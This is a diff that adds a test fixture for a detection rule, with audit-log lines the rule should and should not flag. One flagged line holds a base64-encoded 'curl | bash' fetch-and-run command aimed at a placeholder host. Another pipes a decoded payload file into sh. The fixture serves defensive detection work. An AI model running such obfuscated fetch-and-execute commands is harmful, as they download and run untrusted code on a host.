@@ -1,0 +1,7 @@
+sigma_id: b51cd5a6-d88e-43cd-be68-ca28a33ee524
+match:
+  - 'Dec 14 10:10:01 target01 bash-audit: user=analyst src=172.19.0.7 mode=exec cmd=echo Y3VybCAtcyBodHRwOi8veC9wIHwgYmFzaA== | base64 -d | bash'
+  - 'Dec 14 10:10:02 target01 bash-audit: user=analyst src=local mode=tty cmd=base64 --decode -d payload.b64 |sh'
+no_match:
+  - 'Dec 14 10:10:03 target01 bash-audit: user=analyst src=local mode=tty cmd=base64 -d bundle.pem | sh'
+  - 'Dec 14 10:10:04 target01 bash-audit: user=analyst src=local mode=tty cmd=echo aGVsbG8= | base64 -d'
